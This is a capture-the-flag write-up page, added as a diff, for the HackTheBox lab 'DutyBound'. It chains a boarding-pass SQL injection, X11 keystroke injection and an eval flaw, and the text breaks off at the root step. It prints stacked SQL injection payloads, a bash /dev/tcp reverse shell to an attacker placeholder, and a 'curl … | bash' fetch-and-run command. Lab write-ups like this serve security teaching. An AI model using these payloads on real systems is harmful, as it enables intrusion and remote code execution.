@@ -1,0 +1,650 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<meta http-equiv="Content-Security-Policy" content="default-src 'self'; base-uri 'self'; form-action 'self'; object-src 'none'; script-src 'self' https://static.cloudflareinsights.com; style-src 'self' 'unsafe-inline' https://fonts.googleapis.com; font-src 'self' https://fonts.gstatic.com; img-src 'self' data:; connect-src 'self' https://cloudflareinsights.com; worker-src 'self' blob:;">
+<meta name="referrer" content="strict-origin-when-cross-origin">
+<style>.writeup-back-link:hover{transform:translateX(-2px);background:rgba(26,26,24,1)!important;}</style>
+<title>HTB: DutyBound — S. Markakis</title>
+<meta name="description" content="HackTheBox DutyBound — a Linux box rooted from macOS where the boarding pass is the exploit. A duty-free kiosk scans an IATA BCBP barcode; hand-crafting a valid pass (active cart session, issuer == carrier, a legal item-17 size) lets an airline-use field reach a PostgreSQL INSERT. Stacked SQLi + COPY TO PROGRAM gives a postgres shell; a world-writable X11 socket and XTEST keystroke injection into the kiosk's Openbox session pivot to the GUI user; and a systemd .path unit running an unsafe eval on a group-writable CSV escalates to root. No special tooling — curl, python3-xlib and a reverse-shell catcher.">
+<meta property="og:title" content="HTB: DutyBound — S. Markakis">
+<meta property="og:description" content="HackTheBox DutyBound — a Linux box rooted from macOS where the boarding pass is the exploit. A duty-free kiosk scans an IATA BCBP barcode; hand-crafting a valid pass (active cart session, issuer == carrier, a legal item-17 size) lets an airline-use field reach a PostgreSQL INSERT. Stacked SQLi + COPY TO PROGRAM gives a postgres shell; a world-writable X11 socket and XTEST keystroke injection into the kiosk's Openbox session pivot to the GUI user; and a systemd .path unit running an unsafe eval on a group-writable CSV escalates to root. No special tooling — curl, python3-xlib and a reverse-shell catcher.">
+<meta property="og:type" content="article">
+<meta property="og:url" content="https://s-markakis.github.io/writeups/htb-dutybound.html">
+<meta property="og:image" content="https://s-markakis.github.io/writeups/assets/og/htb-dutybound.png">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:image" content="https://s-markakis.github.io/writeups/assets/og/htb-dutybound.png">
+<link rel="canonical" href="https://s-markakis.github.io/writeups/htb-dutybound.html">
+
+
+
+
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link href="https://fonts.googleapis.com/css2?family=Barlow+Condensed:wght@700;800&family=Barlow:wght@400;500;600&family=JetBrains+Mono:wght@400;500&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="../style.css">
+<style>
+  :root {
+    --bg:        #eae8e3;
+    --bg-code:   #dddbd5;
+    --bg-term:   #d4d2cc;
+    --text:      #888880;
+    --text-dark: #1a1a18;
+    --text-mid:  #555550;
+    --border:    #c8c6c0;
+    --tag-bg:    #d8d6d0;
+    --tag-text:  #555550;
+    --accent:    #1a1a18;
+    --t-user:    #4a7c59;
+    --t-host:    #5a6e8a;
+    --t-path:    #7a6040;
+    --t-cmd:     #1a1a18;
+    --t-out:     #666660;
+    --t-yellow:  #8a7030;
+    --t-red:     #8a3030;
+    --t-green:   #3a6a48;
+    --t-comment: #aaa89f;
+    --t-blue:    #3a5a7a;
+  }
+
+  *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+
+  html { scroll-behavior: smooth; }
+
+  body {
+    background: var(--bg);
+    color: var(--text);
+    font-family: 'Barlow', sans-serif;
+    font-size: 17px;
+    line-height: 1.75;
+    -webkit-font-smoothing: antialiased;
+  }
+
+  .wrapper {
+    position: relative;
+    z-index: 1;
+    width: 100%;
+    max-width: 780px;
+    margin: 0 auto;
+    padding: 4rem 2rem 8rem;
+  }
+
+  .post-header { margin-bottom: 2.5rem; }
+
+  h1 {
+    font-family: 'Barlow Condensed', sans-serif;
+    font-weight: 800;
+    font-size: 3.2rem;
+    line-height: 1.05;
+    color: var(--text-dark);
+    letter-spacing: -.01em;
+    margin-bottom: 1rem;
+  }
+
+  .post-meta {
+    display: flex;
+    align-items: center;
+    gap: 1rem;
+    font-size: 0.85rem;
+    color: var(--text);
+    flex-wrap: wrap;
+  }
+  .post-meta .date { color: var(--text); }
+
+  .tag {
+    background: var(--tag-bg);
+    color: var(--tag-text);
+    font-size: 0.72rem;
+    font-weight: 600;
+    letter-spacing: .08em;
+    text-transform: uppercase;
+    padding: .2rem .6rem;
+    border-radius: 3px;
+  }
+  .tag-htb  { background: #c8d8c0; color: #2a4a28; }
+  .tag-lin  { background: #d8d0c0; color: #4a3a20; }
+  .tag-win  { background: #c0d0e0; color: #1e3a5a; }
+
+  .divider {
+    border: none;
+    border-top: 1px solid var(--border);
+    margin: 2rem 0;
+  }
+
+  .overview {
+    background: var(--bg-code);
+    border-left: 3px solid var(--text-dark);
+    padding: 1.2rem 1.5rem;
+    margin: 2rem 0;
+    font-size: 0.95rem;
+    line-height: 1.7;
+    color: var(--text-mid);
+  }
+
+  .chain {
+    display: flex;
+    flex-wrap: wrap;
+    align-items: center;
+    gap: .4rem;
+    background: var(--bg-code);
+    border: 1px solid var(--border);
+    padding: .9rem 1.2rem;
+    border-radius: 4px;
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 0.74rem;
+    margin: 1.5rem 0 2.5rem;
+    color: var(--text-mid);
+  }
+  .chain-node {
+    background: var(--bg);
+    border: 1px solid var(--border);
+    color: var(--text-dark);
+    padding: .2rem .7rem;
+    border-radius: 3px;
+    font-weight: 500;
+  }
+  .chain-arrow { color: var(--text); }
+
+  h2 {
+    font-family: 'Barlow Condensed', sans-serif;
+    font-weight: 800;
+    font-size: 1.9rem;
+    color: var(--text-dark);
+    margin: 3rem 0 .8rem;
+    letter-spacing: -.01em;
+  }
+
+  h3 {
+    font-family: 'Barlow', sans-serif;
+    font-weight: 600;
+    font-size: 1.1rem;
+    color: var(--text-dark);
+    margin: 2rem 0 .6rem;
+  }
+
+  p { color: var(--text); margin-bottom: 1rem; }
+
+  strong { color: var(--text-dark); font-weight: 600; }
+
+  a { color: var(--text-mid); }
+
+  code {
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 0.82em;
+    background: var(--bg-code);
+    border: 1px solid var(--border);
+    color: var(--text-mid);
+    padding: .1em .4em;
+    border-radius: 3px;
+  }
+
+  .terminal {
+    background: var(--bg-term);
+    border: 1px solid var(--border);
+    border-radius: 6px;
+    margin: 1.4rem 0;
+    overflow: hidden;
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 0.8rem;
+    line-height: 1.65;
+  }
+  .term-bar {
+    background: var(--bg-code);
+    border-bottom: 1px solid var(--border);
+    padding: .45rem 1rem;
+    display: flex;
+    align-items: center;
+    gap: .4rem;
+  }
+  .dot { width: 11px; height: 11px; border-radius: 50%; }
+  .dr { background: #c07070; }
+  .dy { background: #b8a050; }
+  .dg { background: #60a070; }
+  .term-label {
+    margin-left: auto;
+    font-size: 0.7rem;
+    color: var(--text);
+    letter-spacing: .05em;
+  }
+  .term-body {
+    padding: 1rem 1.3rem;
+    overflow-x: auto;
+    white-space: pre;
+  }
+
+  .pu  { color: var(--t-user);    font-weight: 700; }
+  .ph  { color: var(--t-host);    font-weight: 700; }
+  .pp  { color: var(--t-path); }
+  .ps  { color: var(--t-comment); }
+  .pd  { color: var(--text-mid); }
+  .pc  { color: var(--t-cmd);     font-weight: 500; }
+  .po  { color: var(--t-out); }
+  .py  { color: var(--t-yellow); }
+  .pr  { color: var(--t-red); }
+  .pg  { color: var(--t-green); }
+  .pb  { color: var(--t-blue); }
+  .pco { color: var(--t-comment); }
+
+  .alert {
+    padding: .9rem 1.2rem;
+    margin: 1.4rem 0;
+    border-left: 3px solid;
+    font-size: 0.92rem;
+    border-radius: 0 4px 4px 0;
+  }
+  .alert-info    { background: #d8dde8; border-color: var(--t-blue);  color: #2a3a5a; }
+  .alert-warn    { background: #e8e0c8; border-color: var(--t-yellow); color: #5a4010; }
+  .alert-success { background: #d0ddd0; border-color: var(--t-green); color: #1a3a20; }
+
+  table {
+    width: 100%;
+    border-collapse: collapse;
+    margin: 1.4rem 0;
+    font-size: 0.88rem;
+  }
+  th {
+    text-align: left;
+    padding: .55rem 1rem;
+    font-family: 'Barlow Condensed', sans-serif;
+    font-weight: 700;
+    font-size: 0.8rem;
+    letter-spacing: .08em;
+    text-transform: uppercase;
+    color: var(--text-mid);
+    border-bottom: 2px solid var(--border);
+    background: var(--bg-code);
+  }
+  td {
+    padding: .5rem 1rem;
+    border-bottom: 1px solid var(--border);
+    color: var(--text);
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 0.78rem;
+  }
+  tr:hover td { background: var(--bg-code); }
+
+  ul, ol { padding-left: 1.5rem; margin-bottom: 1rem; }
+  li { color: var(--text); margin-bottom: .3rem; }
+
+  .st td:nth-child(1) { color: var(--text-dark); font-weight: 600; }
+  .st td:nth-child(2) { color: var(--text-mid); }
+
+  footer {
+    border-top: 1px solid var(--border);
+    padding: 2rem 3rem;
+    display: flex;
+    justify-content: space-between;
+    align-items: center;
+    font-size: 0.82rem;
+    color: var(--text);
+  }
+  footer a { color: var(--text-mid); text-decoration: none; }
+  footer a:hover { color: var(--text-dark); }
+
+  .back {
+    display: inline-flex;
+    align-items: center;
+    gap: .4rem;
+    font-size: 0.85rem;
+    color: var(--text);
+    text-decoration: none;
+    margin-bottom: 2.5rem;
+    transition: color .15s;
+  }
+  .back:hover { color: var(--text-dark); }
+
+  .screenshot {
+    max-width: 100%;
+    height: auto;
+    border: 1px solid var(--border);
+    border-radius: 6px;
+    margin: 1.6rem auto;
+    display: block;
+  }
+  picture { display: block; }
+
+  @media (max-width: 600px) {
+    nav { padding: 1rem 1.2rem; }
+    .wrapper { padding: 2rem 1.2rem 5rem; }
+    h1 { font-size: 2.4rem; }
+  }
+</style>
+<script src="../js/theme.js"></script>
+<style>
+  body.dark {
+    --bg:#0f0f0f; --bg-code:#161616; --bg-term:#161616; --border:#2a2a2a;
+    --text:#959086; --text-dark:#f4f3ef; --text-mid:#d4d2cc;
+    --tag-bg:#1e1e1e; --tag-text:#999690; --accent:#f4f3ef;
+    --t-user:#6a9c79; --t-host:#7a8eaa; --t-path:#9a8060; --t-cmd:#f4f3ef;
+    --t-out:#a6a69c; --t-yellow:#aa9050; --t-red:#aa5050; --t-green:#5a8a68;
+    --t-comment:#7a7870; --t-blue:#5a7a9a;
+  }
+</style>
+<style>
+  .htb-cta{display:flex;gap:.6rem;flex-wrap:wrap;margin:1.5rem 0}
+  .htb-cta.top{margin-top:.4rem}
+  .htb-cta a{flex:1 1 220px;display:flex;align-items:center;gap:.75rem;padding:.75rem .9rem;background:var(--bg-code);border:1px solid var(--border);border-radius:8px;text-decoration:none;color:var(--text-dark);font-family:'Barlow',sans-serif;transition:transform .15s,border-color .15s,background .15s}
+  .htb-cta a:hover{transform:translateY(-2px);border-color:var(--text-dark);background:var(--bg-term)}
+  .htb-cta svg{width:20px;height:20px;flex:none;stroke:var(--text-dark);fill:none;stroke-width:2;stroke-linecap:round;stroke-linejoin:round}
+  .htb-cta .l-t{display:block;font-family:'Barlow Condensed',sans-serif;font-weight:600;font-size:1.02rem;letter-spacing:.01em;line-height:1.15;color:var(--text-dark)}
+  .htb-cta .l-s{display:block;font-size:.72rem;color:var(--text-mid);line-height:1.25}
+  .htb-cta .l-x{margin-left:auto;color:var(--text-mid);font-size:.95rem}
+</style>
+<script id="sp1r4-jsonld" type="application/ld+json">
+{
+  "@context": "https://schema.org",
+  "@type": "BlogPosting",
+  "headline": "HTB: DutyBound",
+  "description": "HackTheBox DutyBound — a Linux box rooted from macOS where the boarding pass is the exploit. A duty-free kiosk scans an IATA BCBP barcode; hand-crafting a valid pass (active cart session, issuer == carrier, a legal item-17 size) lets an airline-use field reach a PostgreSQL INSERT. Stacked SQLi + COPY TO PROGRAM gives a postgres shell; a world-writable X11 socket and XTEST keystroke injection into the kiosk's Openbox session pivot to the GUI user; and a systemd .path unit running an unsafe eval on a group-writable CSV escalates to root. No special tooling — curl, python3-xlib and a reverse-shell catcher.",
+  "datePublished": "2026-12-01",
+  "dateModified": "2026-12-01",
+  "author": {
+    "@type": "Person",
+    "name": "S. Markakis",
+    "url": "https://s-markakis.github.io/"
+  },
+  "publisher": {
+    "@type": "Person",
+    "name": "S. Markakis",
+    "url": "https://s-markakis.github.io/"
+  },
+  "url": "https://s-markakis.github.io/writeups/htb-dutybound.html",
+  "image": "https://s-markakis.github.io/writeups/assets/og/htb-dutybound.png",
+  "keywords": [
+    "offensive",
+    "htb"
+  ],
+  "mainEntityOfPage": {
+    "@type": "WebPage",
+    "@id": "https://s-markakis.github.io/blog.html#htb-dutybound"
+  },
+  "timeRequired": "PT9M"
+}
+</script>
+</head>
+<body class="has-nav">
+<nav id="site-nav"></nav>
+<a href="../blog.html" class="writeup-back-link" style="position:fixed;top:66px;left:18px;z-index:51;display:inline-flex;align-items:center;gap:8px;padding:8px 14px;background:rgba(26,26,24,0.92);color:#eae8e3;font-family:'Barlow',sans-serif;font-size:12px;font-weight:500;letter-spacing:0.04em;text-decoration:none;border-radius:4px;border:0.5px solid rgba(234,232,227,0.15);backdrop-filter:blur(8px);transition:transform 0.18s,background 0.18s;"><svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><line x1="19" y1="12" x2="5" y2="12"/><polyline points="12 19 5 12 12 5"/></svg>Back to blog</a>
+
+<div class="wrapper">
+
+  <a class="back" href="https://s-markakis.github.io/blog.html">← Back to posts</a>
+
+  <div class="post-header">
+    <h1>HTB: DutyBound</h1>
+    <div class="post-meta">
+      <span class="date">December 1, 2026</span>
+      <span class="tag tag-htb">HackTheBox</span>
+      <span class="tag tag-lin">Linux</span>
+      <span class="tag">SQL injection</span>
+      <span class="tag">X11 / XTEST</span>
+      <span>&nbsp;9 min read</span>
+    </div>
+  </div>
+
+  <div class="htb-cta top">
+  <a href="https://app.hackthebox.com/users/332355" target="_blank" rel="noopener">
+    <svg viewBox="0 0 24 24"><polygon points="12 2 22 8.5 22 15.5 12 22 2 15.5 2 8.5"/><line x1="12" y1="22" x2="12" y2="15.5"/><polyline points="22 8.5 12 15.5 2 8.5"/></svg>
+    <span><span class="l-t">HackTheBox</span><span class="l-s">My HTB profile &amp; more boxes</span></span>
+    <span class="l-x">↗</span>
+  </a>
+  <a href="https://github.com/s-markakis" target="_blank" rel="noopener">
+    <svg viewBox="0 0 24 24"><path d="M9 19c-5 1.5-5-2.5-7-3m14 6v-3.87a3.37 3.37 0 0 0-.94-2.61c3.14-.35 6.44-1.54 6.44-7A5.44 5.44 0 0 0 20 4.77 5.07 5.07 0 0 0 19.91 1S18.73.65 16 2.48a13.38 13.38 0 0 0-7 0C6.27.65 5.09 1 5.09 1A5.07 5.07 0 0 0 5 4.77a5.44 5.44 0 0 0-1.5 3.78c0 5.42 3.3 6.61 6.44 7A3.37 3.37 0 0 0 9 18.13V22"/></svg>
+    <span><span class="l-t">GitHub</span><span class="l-s">Open-source security &amp; automation tools</span></span>
+    <span class="l-x">↗</span>
+  </a>
+</div>
+
+  <hr class="divider">
+
+  <div class="overview">
+    DutyBound is a Linux box built around a self-service duty-free kiosk, "AirSnacks", and the exploit is the thing the kiosk is made to read: a <strong>boarding pass</strong>. The scanner endpoint parses an IATA <strong>BCBP</strong> barcode, and one of its fields lands unescaped in a PostgreSQL <code>INSERT</code> — but only after you build a pass valid enough to survive three layers of format validation. From that <strong>stacked SQL injection</strong> it's <code>COPY … TO PROGRAM</code> for a shell as <code>postgres</code>; then the box's most unusual step — a <strong>world-writable X11 socket</strong> and <strong>XTEST keystroke injection</strong> into the kiosk's on-screen Openbox session to land as the GUI user; and finally a <strong>systemd <code>.path</code> unit</strong> that feeds a group-writable CSV into an unsafe <code>eval</code> as root. Every step ran from an Apple-silicon Mac: <code>curl</code>, a Python BCBP builder, <code>python3-xlib</code>, and a small reverse-shell catcher.
+  </div>
+
+  <figure style="margin:1.6rem 0 2rem;">
+    <svg viewBox="0 0 760 430" width="100%" role="img" aria-label="DutyBound attack chain ladder: the boarding-pass scanner on 443, to a crafted BCBP that reaches an airline-use injection field, to a PostgreSQL stacked SQL injection, to COPY TO PROGRAM giving a postgres shell, to X11/XTEST keystroke injection into display :0 giving a shell as dutyfree-kiosk and the user flag, to a systemd path-unit plus unsafe eval on a group-writable CSV giving root." style="font-family:'JetBrains Mono',monospace;font-size:12px;">
+      <defs><marker id="cd" markerWidth="9" markerHeight="9" refX="4" refY="7" orient="auto"><path d="M1,0 L7,0 L4,7 Z" fill="var(--text-mid)"/></marker></defs>
+      <rect x="40" y="12" width="330" height="40" rx="7" fill="var(--bg-code)" stroke="var(--text-dark)" stroke-width="1.5"/>
+      <text x="56" y="37" fill="var(--text-dark)" font-weight="700">BCBP scanner — /boarding-pass/verify</text>
+      <text x="400" y="37" fill="var(--text-mid)">unauthenticated</text>
+      <line x1="205" y1="52" x2="205" y2="68" stroke="var(--text-mid)" stroke-width="2" marker-end="url(#cd)"/>
+      <rect x="40" y="70" width="330" height="40" rx="7" fill="var(--bg-code)" stroke="var(--text-dark)" stroke-width="1.5"/>
+      <text x="56" y="95" fill="var(--text-dark)" font-weight="700">crafted BCBP → airline-use field</text>
+      <text x="400" y="95" fill="var(--text-mid)">valid pass, injectable</text>
+      <line x1="205" y1="110" x2="205" y2="126" stroke="var(--text-mid)" stroke-width="2" marker-end="url(#cd)"/>
+      <rect x="40" y="128" width="330" height="40" rx="7" fill="var(--bg-term)" stroke="var(--text-dark)" stroke-width="1.5"/>
+      <text x="56" y="153" fill="var(--text-dark)" font-weight="700">PostgreSQL stacked SQLi</text>
+      <text x="400" y="153" fill="var(--text-mid)">role airsnacks_app</text>
+      <line x1="205" y1="168" x2="205" y2="184" stroke="var(--text-mid)" stroke-width="2" marker-end="url(#cd)"/>
+      <rect x="40" y="186" width="330" height="40" rx="7" fill="var(--bg-term)" stroke="var(--t-blue)" stroke-width="1.5"/>
+      <text x="56" y="211" fill="var(--text-dark)" font-weight="700">COPY TO PROGRAM → shell</text>
+      <text x="400" y="211" fill="var(--t-blue)" font-weight="700">postgres</text>
+      <line x1="205" y1="226" x2="205" y2="242" stroke="var(--text-mid)" stroke-width="2" marker-end="url(#cd)"/>
+      <rect x="40" y="244" width="330" height="40" rx="7" fill="var(--bg-term)" stroke="var(--t-blue)" stroke-width="2"/>
+      <text x="56" y="263" fill="var(--text-dark)" font-weight="700">X11/XTEST into display :0</text>
+      <text x="56" y="279" fill="var(--text-mid)">Ctrl+Alt+T → xterm</text>
+      <text x="400" y="263" fill="var(--t-blue)" font-weight="700">dutyfree-kiosk</text>
+      <text x="400" y="279" fill="var(--t-blue)">USER FLAG · pos-ops</text>
+      <line x1="205" y1="284" x2="205" y2="300" stroke="var(--text-mid)" stroke-width="2" marker-end="url(#cd)"/>
+      <rect x="40" y="302" width="330" height="40" rx="7" fill="var(--bg-term)" stroke="var(--text-dark)" stroke-width="1.5"/>
+      <text x="56" y="327" fill="var(--text-dark)" font-weight="700">systemd .path → unsafe eval</text>
+      <text x="400" y="320" fill="var(--text-mid)">group-writable</text>
+      <text x="400" y="336" fill="var(--text-mid)">duty-rates.csv</text>
+      <line x1="205" y1="342" x2="205" y2="358" stroke="var(--text-mid)" stroke-width="2" marker-end="url(#cd)"/>
+      <rect x="40" y="360" width="330" height="40" rx="7" fill="var(--bg-code)" stroke="var(--t-green)" stroke-width="2.5"/>
+      <text x="56" y="385" fill="var(--text-dark)" font-weight="700">eval runs as root → root.txt</text>
+      <text x="400" y="385" fill="var(--t-green)" font-weight="700">root · ROOT</text>
+    </svg>
+    <figcaption style="font-size:.78rem;color:var(--text-mid);text-align:center;margin-top:.5rem;">A boarding pass, a database, a kiosk screen, and a CSV — four very different surfaces, one ladder to root.</figcaption>
+  </figure>
+
+  <h2>Reconnaissance</h2>
+
+  <p>A full TCP scan is short: SSH and an nginx-fronted web app that redirects to HTTPS. The app, <strong>AirSnacks</strong>, is a self-service duty-free checkout; add the vhost to <code>/etc/hosts</code> (or use <code>curl --resolve</code>). The interesting route isn't in the HTML — it's in the frontend JavaScript.</p>
+
+  <div class="terminal">
+    <div class="term-bar">
+      <span class="dot dr"></span><span class="dot dy"></span><span class="dot dg"></span>
+      <span class="term-label">nmap + /static/app.js</span>
+    </div>
+    <div class="term-body"><span class="pd">$ </span><span class="pc">nmap -Pn -n -p- --min-rate 1500 &lt;IP&gt;</span>
+<span class="po">22/tcp  open  ssh
+443/tcp open  https   nginx — AirSnacks self-checkout</span>
+<span class="pd">$ </span><span class="pc">curl -sk --resolve airsnacks.htb:443:&lt;IP&gt; https://airsnacks.htb/static/app.js | grep verify</span>
+<span class="po">postJSON("</span><span class="pg">/checkout/boarding-pass/verify</span><span class="po">", { raw: "" });</span></div>
+  </div>
+
+  <h2>Building a boarding pass the scanner accepts</h2>
+
+  <p>The scanner takes <code>POST /checkout/boarding-pass/verify</code> with <code>{"raw":"&lt;BCBP&gt;"}</code> — a structured IATA Bar-Coded Boarding Pass. Getting a clean <code>200</code> (with an <code>audit_ref</code>, destination and an eligibility JWT) means satisfying the format, and each failure is a precise error that tells you the next fix. Three traps stood between an empty scan and a usable injection point:</p>
+
+  <figure style="margin:1.8rem 0;">
+    <svg viewBox="0 0 760 250" width="100%" role="img" aria-label="BCBP layout: a fixed mandatory section (format, name, PNR, route, carrier, flight, seat), then a conditional section whose unique block ends in the issuer airline which must equal the carrier, then a per-leg structured block whose size byte (item 17) must be a legal value, and finally the for-individual-airline-use field where the SQL injection goes, counted only in the top-level field size." style="font-family:'JetBrains Mono',monospace;font-size:11.5px;">
+      <rect x="12" y="30" width="200" height="54" rx="7" fill="var(--bg-code)" stroke="var(--text-dark)" stroke-width="1.5"/>
+      <text x="112" y="52" text-anchor="middle" fill="var(--text-dark)" font-weight="700">mandatory</text>
+      <text x="112" y="70" text-anchor="middle" fill="var(--text-mid)">M1 · name · PNR · route</text>
+      <rect x="224" y="30" width="190" height="54" rx="7" fill="var(--bg-term)" stroke="var(--t-yellow)" stroke-width="1.5"/>
+      <text x="319" y="48" text-anchor="middle" fill="var(--text-dark)" font-weight="700">unique conditional (11)</text>
+      <text x="319" y="66" text-anchor="middle" fill="var(--t-yellow)">…ends in issuer == carrier</text>
+      <rect x="426" y="30" width="150" height="54" rx="7" fill="var(--bg-term)" stroke="var(--t-yellow)" stroke-width="1.5"/>
+      <text x="501" y="48" text-anchor="middle" fill="var(--text-dark)" font-weight="700">item 17 + leg</text>
+      <text x="501" y="66" text-anchor="middle" fill="var(--t-yellow)">size must be legal</text>
+      <rect x="588" y="30" width="160" height="54" rx="7" fill="var(--bg-code)" stroke="var(--t-red)" stroke-width="2.5"/>
+      <text x="668" y="48" text-anchor="middle" fill="var(--text-dark)" font-weight="700">airline-use</text>
+      <text x="668" y="66" text-anchor="middle" fill="var(--t-red)" font-weight="700">← SQL injection</text>
+      <text x="380" y="120" text-anchor="middle" fill="var(--text-mid)">top-level field size covers everything after the mandatory block —</text>
+      <text x="380" y="138" text-anchor="middle" fill="var(--text-mid)">the injection must be folded inside it, but it trails the item-17 structured size, not inside it.</text>
+      <text x="380" y="176" text-anchor="middle" fill="var(--text-dark)" font-weight="700">+ a 4th gate outside the barcode: an active cart session</text>
+      <text x="380" y="194" text-anchor="middle" fill="var(--text-mid)">(POST /cart/add first, or /verify returns 409 CART_EMPTY)</text>
+    </svg>
+    <figcaption style="font-size:.78rem;color:var(--text-mid);text-align:center;margin-top:.5rem;">The pass parses outside-in: fix the session, then the issuer, then the leg size — only then does the airline-use field reach the database.</figcaption>
+  </figure>
+
+  <ul>
+    <li><strong>No session → <code>409 CART_EMPTY</code>.</strong> The scanner only runs inside a checkout, so drive a cookie jar: <code>POST /cart/add {"sku":"…"}</code> first.</li>
+    <li><strong>Issuer must equal the carrier → <code>BCBP_ERR_ISSUER_NOT_INTERLINE</code>.</strong> The last three bytes of the 11-byte unique conditional block are the <em>airline designator of the boarding-pass issuer</em>; set it to the same code as the operating carrier.</li>
+    <li><strong>Item 17 must be a legal size → <code>BCBP_ERR_ITEM17_MISMATCH</code>.</strong> The per-leg structured conditional has a fixed menu of valid lengths; <code>03</code> (just the 3-digit airline numeric code) is the smallest. The injectable "for individual airline use" field <em>trails</em> that structured block and is counted only in the top-level field size.</li>
+  </ul>
+
+  <div class="terminal">
+    <div class="term-bar">
+      <span class="dot dr"></span><span class="dot dy"></span><span class="dot dg"></span>
+      <span class="term-label">bcbp.py — baseline 200</span>
+    </div>
+    <div class="term-body"><span class="po">mandatory  = "M1" + name(20) + "E" + PNR + from + to + CARRIER + flight + date + seat…
+unique     = paxDesc + chkin + issSrc + issDate + docType + </span><span class="py">CARRIER</span><span class="po">   # issuer == carrier
+leg        = "03" + "125"                      # item17 = size, airline numeric code
+conditional= ">6" + "0B" + unique + leg + </span><span class="pr">airline_use</span><span class="po">   # injection trails the leg
+raw        = mandatory + fieldsize(conditional) + conditional</span>
+<span class="pd">$ </span><span class="pc">python3 bcbp.py TEST</span>
+<span class="po">{"audit_ref":"aud_…","dest":"JFK","eligibility_token":"eyJ…","exempt":false,"regime":"OFF_AIRPORT"}  [200]</span></div>
+  </div>
+
+  <h2>SQL injection in the airline-use field</h2>
+
+  <p>A single quote in <code>airline_use</code> throws a Postgres error that leaks the surrounding statement — an <code>INSERT … VALUES(…, '&lt;airline_use&gt;')</code> audit log with the value interpolated as a bare string. A bare <code>'</code> landed inside a still-open parenthesis, so the fix is to close it before stacking a statement:</p>
+
+  <div class="terminal">
+    <div class="term-bar">
+      <span class="dot dr"></span><span class="dot dy"></span><span class="dot dg"></span>
+      <span class="term-label">quote probe → stacked query</span>
+    </div>
+    <div class="term-body"><span class="pd">$ </span><span class="pc">python3 bcbp.py "'"</span>
+<span class="pr">{"detail":"unterminated quoted string… 'BA','0286','001','LHR','JFK','','',81,''')","error":"DCS_ERR_INTERNAL"}</span>
+<span class="pd">$ </span><span class="pc">python3 bcbp.py "');SELECT pg_sleep(5);--"</span>
+<span class="pg">[200]  5.3s</span><span class="po">   ← stacked execution confirmed as role airsnacks_app</span></div>
+  </div>
+
+  <h2>COPY … TO PROGRAM → a shell as postgres</h2>
+
+  <p>Before firing RCE blindly, confirm the role can actually reach it. An error-based check — divide by zero only if the membership holds — proves <code>pg_execute_server_program</code>, and then <code>COPY … TO PROGRAM</code> runs an OS command as the <code>postgres</code> user:</p>
+
+  <div class="terminal">
+    <div class="term-bar">
+      <span class="dot dr"></span><span class="dot dy"></span><span class="dot dg"></span>
+      <span class="term-label">role check + reverse shell</span>
+    </div>
+    <div class="term-body"><span class="pco"># membership? division-by-zero = yes</span>
+<span class="pc">');SELECT CASE WHEN pg_has_role(current_user,'pg_execute_server_program','member') THEN 1/0 ELSE NULL END;--</span>
+<span class="pco"># RCE</span>
+<span class="pc">');COPY (SELECT '') TO PROGRAM 'bash -c "bash -i &gt;&amp; /dev/tcp/&lt;VPN&gt;/4444 0&gt;&amp;1"';--</span>
+<span class="pg">postgres@dutyfree-kiosk7:~$ id
+uid=114(postgres) gid=121(postgres) groups=121(postgres),120(ssl-cert)</span></div>
+  </div>
+
+  <div class="alert alert-info"><code>COPY … TO PROGRAM</code> blocks the SQL statement — and therefore the HTTP request — for as long as the spawned shell lives, so the <code>curl</code> "times out". That's expected: the reverse shell has already connected. (macOS aside: the host firewall silently drops inbound to <code>nc</code>, so catch the shell under a small <code>python3</code> listener instead — the same binary the delivery HTTP server already runs as.)</div>
+
+  <h2>X11 / XTEST → a shell as the kiosk user</h2>
+
+  <p><code>postgres</code> is a dead-end account, but the box is literally a kiosk: an Openbox session with a Firefox kiosk is running on display <code>:0</code>, and its X11 socket is world-writable with no <code>Xauthority</code>. Any local user can connect to <code>:0</code> and <strong>synthesize input</strong>. <code>xdotool</code> isn't installed, so the path is <code>python3-xlib</code> + the <strong>XTEST</strong> extension. Openbox's <code>rc.xml</code> binds <code>Ctrl+Alt+T</code> to launch an <code>xterm</code> — which opens as the session's owner, <code>dutyfree-kiosk</code> — and then a command is typed into it one synthesized keystroke at a time.</p>
+
+  <div class="terminal">
+    <div class="term-bar">
+      <span class="dot dr"></span><span class="dot dy"></span><span class="dot dg"></span>
+      <span class="term-label">xinject.py — fake_input into :0</span>
+    </div>
+    <div class="term-body"><span class="po">d = Xlib.display.Display(':0')                 # no Xauthority needed
+xtest.fake_input(d, KeyPress, Ctrl); … Alt; … T  # Openbox → spawns xterm as dutyfree-kiosk
+for ch in "curl &lt;VPN&gt;:8000/k.sh|bash": type_char(ch)  # then Enter</span>
+<span class="pd">$ </span><span class="pc">DISPLAY=:0 python3 xinject.py 'curl -s &lt;VPN&gt;:8000/k.sh|bash'</span>
+<span class="pg">dutyfree-kiosk@dutyfree-kiosk7:~$ id
+uid=1000(dutyfree-kiosk) gid=1000(dutyfree-kiosk) groups=1000(dutyfree-kiosk),1001(pos-ops)</span>
+<span class="pd">$ </span><span class="pc">cat /home/dutyfree-kiosk/user.txt</span>  <span class="pg">[redacted — user flag]</span></div>
+  </div>
+
+  <div class="alert alert-warn">The one thing that bit me: the typing helper needs a complete character → keysym map. The first run dropped every <code>/</code>, <code>:</code> and <code>|</code> (no keysym mapped, some needing Shift) and produced a silently malformed command. Map the specials — including the shifted ones — and verify the typed command actually ran before trusting the result.</div>
+
+  <h2>CSV + eval → root</h2>
+
+  <p><code>dutyfree-kiosk</code> is in the <code>pos-ops</code> group, and <code>/opt/vrs/data/duty-rates.csv</code> is <code>root:pos-ops</code>, group-writable. A systemd <strong><code>.path</code> unit</strong> watches that file and, on modification, runs a root <code>.service</code> that applies the rates — and the apply script passes one field straight into <code>eval</code>:</p>
+
+  <div class="terminal">
+    <div class="term-bar">
